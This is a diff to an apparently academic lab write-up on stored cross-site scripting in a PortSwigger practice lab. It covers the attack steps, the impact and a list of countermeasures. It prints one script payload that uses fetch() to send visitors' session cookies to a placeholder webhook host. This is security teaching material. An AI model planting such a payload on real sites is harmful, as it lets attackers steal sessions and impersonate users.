@@ -34,7 +34,7 @@ This lab demonstrates how an attacker can store malicious scripts on a website, 
  **What is Cross-Site Scripting (XSS)**?
 Cross-Site Scripting (XSS) is a type of web security vulnerability that allows attackers to inject malicious scripts (usually JavaScript) into webpages viewed by other users.
 
-⚙ **How XSS Work**s:
+⚙ **How XSS Works**:
 When a website fails to properly validate or encode user input, attackers can inject scripts that:
 - Run in other users’ browsers
 - Steal cookies, session tokens, or sensitive data
@@ -60,9 +60,55 @@ If the site doesn’t sanitize input, any user who loads that page triggers the 
 
 
 
-Execute the script against a vulnerable web application (you can create a basic web
-application for this purpose) and demonstrate the impact of the XSS attack.
+**Execute the script against a vulnerable web application (you can create a basic web
+application for this purpose) and demonstrate the impact of the XSS attack.**
 
+🔐 **Cross-Site Scripting (XSS) Demonstration**
 
-Explain the countermeasures that can be implemented to mitigate XSS vulnerabilities. 
+🎯 Objective
+To demonstrate a stored XSS attack that captures session cookies from a vulnerable web application.
+
+🧪 Steps Performed
+1. Selected Vulnerable Lab:  
+   - Used PortSwigger Web Security Academy's Stored XSS lab.
+
+2. Prepared Webhook Listener:  
+   - Created a webhook using [Webhook.site](https://webhook.site) to capture exfiltrated data.
+
+3. Injected Malicious Script:
+    html
+   <script>
+     fetch("https://your-webhook-url.com/?cookie=" + document.cookie)
+   </script>
+   
+
+4. Execution:  
+   - Posted the script as a comment on the vulnerable site.
+   - When another user loaded the page, the script executed and sent their cookies to your webhook.
+
+5. Verified the Attack:  
+   - Session data appeared on the webhook log.
+   - Demonstrated how attackers can hijack sessions.
+
+⚠ Impact of XSS
+- Data theft: Session hijacking via stolen cookies  
+- User Impersonation: Attackers can act as logged-in users  
+- Trust Abuse: Victims think content comes from a trusted site
+  
+
+**Explain the countermeasures that can be implemented to mitigate XSS vulnerabilities**. 
+
+🔒**prevention & Countermeasures**
+
+To prevent XSS attacks, web applications should implement the following:
+- ✅ Input Sanitization: Clean user input using htmlspecialchars() or similar methods.
+- ✅ Content Security Policy (CSP): Restrict the execution of scripts from unknown sources.
+- ✅ HttpOnly Cookies: Prevent JavaScript access to sensitive cookies.
+- ✅ Secure Flag on Cookies: Ensure cookies are only sent over HTTPS.
+- ✅ Escape Dynamic Output: Especially when rendering user-generated content.
+- ✅ Use Security Libraries & Frameworks: That auto-handle escaping and validation.
+- ✅ Web Application Firewalls (WAF): To detect and block common attack patterns.
+
+  NOTE: kindly find attached screenshots and data of all sites demonstrating the executions. 
+
 
